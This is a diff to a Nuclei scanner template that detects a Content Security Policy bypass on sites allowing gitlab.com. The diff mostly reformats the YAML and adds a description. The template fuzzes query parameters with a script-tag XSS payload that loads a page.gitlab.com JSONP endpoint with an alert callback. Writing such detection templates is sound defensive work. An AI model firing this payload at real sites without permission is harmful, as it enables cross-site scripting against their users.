@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,gitlab-page,vuln
 
+  description: A Content Security Policy (CSP) on a GitLab Page can be bypassed. This weakens protection against malicious code, increasing the risk of web attacks. The IT team or developers should review and update the GitLab Page's CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "gitlab.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "gitlab.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: gitlab_page_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: gitlab_page_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://page.gitlab.com/index.php/form/getForm?munchkinId=194-VVC-221&form=1077&callback=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://page.gitlab.com/index.php/form/getForm?munchkinId=194-VVC-221&form=1077&callback=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "gitlab_page_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "gitlab_page_csp_xss == true"
 # digest: 490a0046304402200acc53b34f1d448f4b8b51bebbbb41d5b80088741bd9d5d0ec173e1e2671bf65022000f0847a68840900a65fdf3eee2f05290fb724ee7bcfdcd8580af4c8706ec420:922c64590222798bb761d5b6d8e72950
